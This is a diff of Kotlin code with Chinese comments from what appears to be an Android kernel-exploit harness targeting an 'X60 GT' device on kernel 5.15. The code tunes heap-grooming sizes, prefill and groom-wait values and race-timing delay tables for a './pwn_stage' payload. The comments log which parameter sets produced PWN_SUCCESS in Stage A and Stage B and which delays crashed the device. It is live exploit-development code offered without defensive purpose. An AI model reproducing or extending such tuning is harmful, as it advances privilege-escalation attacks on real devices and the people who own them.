@@ -1401,26 +1401,21 @@ done
             return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 REBIRTH_DELAYS=${delays[phase % delays.size]} "
         }
         val is515Default = deviceInfo().kernel.startsWith("5.15.")
-        // X60 GT (g240cf8782771)：【2026-12-27 实测回退】12/26 13:27 唯一 PWN_SUCCESS
-        // 用 behind=2048B（旧 payload 默认值）；8225930 把首轮改成 512B 后，
-        // 11:23 全量扫描 2781 次零命中、全绿门限全是 rmem=1344 假阳性。
-        // 首轮恢复 2048B 复现实证成功配置，其他尺寸留作 QUARANTINE 重试相位轮换。
-        // 【2026-12-27 自动重启收敛】12/26 11:02(attempt=96) 与 12/27 11:43(attempt=56)
-        // 两次整机自动重启都精确停在 delay=44 lead=0 qlag=0；从 240cf 扫描表剔除 44us 档，
-        // 并把唯一成功档 60us 前置。REBIRTH_DELAYS 由 payload 原生支持（上限 64 项）。
-        // 【2026-12-27 按唯一成功记录复现】12/26 13:27 PWN_SUCCESS 跑的是
-        // 固定 behind=2048B + payload 原生 40 项 delay 表、零 env 覆盖：
-        // Stage A attempt=51 delay=84 lead=2000 qlag=0 combo=1(0/1/4/7)，
-        // Stage B attempt=13 delay=60 lead=0 qlag=500 同几何。
-        // 新表把 84 放在 index=3（ti=3%8=3 -> timing_table[3]={2000,0} 精确配对），
-        // 60 放 index=0；44us 仍剔除防整机重启。240cf payload 不识别
-        // REBIRTH_PREFILL_PLAIN / REBIRTH_GROOM_WAIT_MS，故不再传这两个无效参数。
-        // 12/11 实测 1024B 重试 2038 次门限零真命中，故前 4 相位保持 2048B。
+        // X60 GT (g240cf8782771)：【2026-12-27 12:44 成功实证】另一构建版本（240cf 移植了 prefill/groom 旋钮）
+        // 首轮 512/2560/40 QUARANTINE（'B' 哨兵），自动重试相位 1 用
+        // KP_BEHIND_SIZE=1024 REBIRTH_PREFILL_PLAIN=2304 REBIRTH_GROOM_WAIT_MS=25
+        // 拿下 Stage A 与 Stage B（STEP attempt=11 delay=104 cpus 0/1/4/7 lead=0 qlag=500 -> PWN_SUCCESS）。
+        // 本仓库 payload 已移植同一旋钮，故首轮直接用成功相位；delay 表为原生 40 项表
+        // 去掉两次触发整机重启的 44us，并让 index=14 保持 104 以复现成功 Stage B 档。
         fun agi240ScanEnv(phase: Int): String {
-            val bsz = intArrayOf(2048, 2048, 2048, 2048, 1024, 256, 1536, 64, 512)[phase % 9]
-            val delays = "60,64,68,84,72,76,80,88,96,104,112,120,128,136,144,160,176,192,208,40,48,52,56"
+            val bsz = intArrayOf(1024, 512, 1024, 512, 1024, 256, 1536, 64, 2048)[phase % 9]
+            val p = intArrayOf(2304, 2560, 2560, 2304)[phase % 4]
+            val g = intArrayOf(25, 40, 40, 25)[phase % 4]
+            val delays = "40,48,52,56,60,64,68,72,76,80,84,88,96,112,104,48,52,56," +
+                "60,64,68,72,76,80,84,48,56,64,72,80,120,128,136,144,160,176,192,208"
             return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 " +
-                "KP_BEHIND_SIZE=$bsz REBIRTH_DELAYS=$delays "
+                "KP_BEHIND_SIZE=$bsz REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g " +
+                "REBIRTH_DELAYS=$delays "
         }
         fun startStage(env: String) {
             // 【坑】环境变量必须经 env 传给 setsid 启动的程序。直接写 `setsid REBIRTH_SCAN=1 ./pwn_stage`
